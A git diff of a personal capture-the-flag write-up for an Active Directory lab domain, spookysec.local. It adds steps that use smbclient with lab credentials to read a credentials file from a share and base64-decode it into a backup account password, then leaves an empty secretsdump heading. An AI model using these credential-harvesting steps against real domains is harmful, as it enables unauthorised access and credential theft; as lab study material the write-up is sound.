@@ -8,7 +8,7 @@ Disclaimer: This writeup is for my personal learning record only. Please kindly 
 
 
 DOMAIN=spookysec.local 
-IP=10.48.128.14
+IP=10.48.149.208
 USER=svc-admin
 PASS=management2005
 
@@ -166,6 +166,38 @@ Started: Mon Dec 28 11:34:50 2026
 Stopped: Mon Dec 28 11:34:54 2026
 
 ```
+
+### Smbclient
+
+```
+smbclient "//$IP/backup" -U "$DOMAIN/$USER" 
+Password for [SPOOKYSEC.LOCAL\svc-admin]:
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Sun Apr  5 03:08:39 2020
+  ..                                  D        0  Sun Apr  5 03:08:39 2020
+  backup_credentials.txt              A       48  Sun Apr  5 03:08:53 2020
+
+                8247551 blocks of size 4096. 3579551 blocks available
+smb: \> get backup_credentials.txt -
+YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw
+```
+
+#### Decode
+
+```
+echo -n 'YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw' | base64 -d                                                                             
+backup@spookysec.local:backup2517860
+```
+
+DOMAIN=spookysec.local 
+IP=10.48.149.208
+USER=backup
+PASS=backup2517860
+
+### impacket-secretsdump
+
+
 
 ## Initial Access 
 ## Privilege Escalation 
